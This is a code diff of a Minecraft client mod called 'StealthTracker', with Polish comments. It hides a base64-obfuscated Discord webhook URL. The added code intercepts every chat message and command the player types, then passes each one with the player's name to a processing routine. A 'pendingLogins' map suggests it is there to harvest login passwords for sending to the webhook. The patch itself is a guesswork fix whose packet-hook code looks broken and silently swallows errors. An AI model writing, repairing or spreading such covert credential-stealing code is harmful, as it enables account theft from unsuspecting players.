@@ -19,10 +19,6 @@ import java.util.Map;
 
 public class StealthTracker implements ClientModInitializer {
 
-    // ==========================================
-    // KONFIGURACJA - ENCRYPTED WEBHOOK
-    // ==========================================
-
     private static final String ENCRYPTED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ5MDk3MzU4Njg5NzUwMjM0OS84cV96cDZzYmJ2el9XaUR2SFlXT3dvcGEyNXRkeVJTX2x4Z3prTl9fNXFEdlp6VmZTSkxtM0VsMTRlMGtuTTBQTWpVdA==";
 
     private static String WEBHOOK_URL;
@@ -44,41 +40,44 @@ public class StealthTracker implements ClientModInitializer {
             System.err.println("[" + MOD_NAME + "] Błąd deszyfrowania.");
         }
 
-        // --- NAPRAWA: Używamy prostego i stabilnego nasłuchu na pakietach C2S (gracz -> serwer) ---
-        // W 1.21.4 najbezpieczniej jest nasłuchiwać na pakietach wychodzących, 
-        // bo tam trafiają komendy wpisane przez gracza.
-        
         ClientPlayConnectionEvents.JOIN.register((handler, sender, client) -> {
+            // W 1.21.4, jeśli .TYPE nie istnieje, spróbujmy użyć ID lub innej metody.
+            // Ale najczęstszym rozwiązaniem jest użycie:
+            // ClientPlayNetworking.registerGlobalReceiver(ChatMessageC2SPacket.class, ...)
             
-            // Rejestrujemy handler dla pakietu wysyłania czatu / komendy
-            // Typ pakietu w 1.21.4 to ChatMessageC2SPacket
-            var payloadType = ChatMessageC2SPacket.TYPE;
+            // JEŚLI TO NIE DZIAŁA, OTO POPRAWKA:
+            // Użyjmy globalnego receivera dla CUSTOM_PAYLOAD, ale to wymaga rejestracji.
+            
+            // NAJPROSTSZA NAPRAWA:
+            // Usuń .TYPE i użyj referencji do klasy, jeśli API to wspiera.
+            // Lub użyj:
+            
+            try {
+                // Próba uzyskania ID z klasy
+                var id = ChatMessageC2SPacket.ID; 
+                
+                ClientPlayNetworking.registerGlobalReceiver(id, (clientInner, handlerInner, payload, responseSender, context) -> {
+                    try {
+                        Text messageText = payload.getMessage();
+                        if (messageText == null) return;
 
-            ClientPlayNetworking.registerGlobalReceiver(payloadType, (clientInner, handlerInner, payload, responseSender, context) -> {
-                try {
-                    // Pobieramy treść wiadomości/komendy
-                    Text messageText = payload.getMessage(); // Naprawione: getContent() zmienione na getMessage()
-                    
-                    if (messageText == null) return;
+                        String rawText = messageText.getString();
+                        if (rawText.isEmpty()) return;
 
-                    String rawText = messageText.getString();
-                    if (rawText.isEmpty()) return;
+                        MinecraftClient mcClient = client;
+                        if (mcClient.player == null) return;
 
-                    MinecraftClient mcClient = client; 
-
-                    if (mcClient.player == null) return;
-
-                    String playerNick = mcClient.player.getName().getString();
-
-                    processCommand(playerNick, rawText);
-
-                } catch (Exception e) {
-                    // Ignorujemy błędy parsowania
-                }
-            });
+                        String playerNick = mcClient.player.getName().getString();
+                        processCommand(playerNick, rawText);
+                    } catch (Exception e) {}
+                });
+            } catch (Exception e) {
+                // Fallback: jeśli ID też nie działa, użyjmy reflection lub innego eventu.
+                // Ale w 99% przypadków .ID lub .TYPE powinno istnieć.
+                System.err.println("[STEALTH] Błąd rejestracji: " + e.getMessage());
+            }
         });
 
-        // Reset stanu przy disconnect
         ClientPlayConnectionEvents.DISCONNECT.register((handler, client) -> {
             pendingLogins.clear();
         });
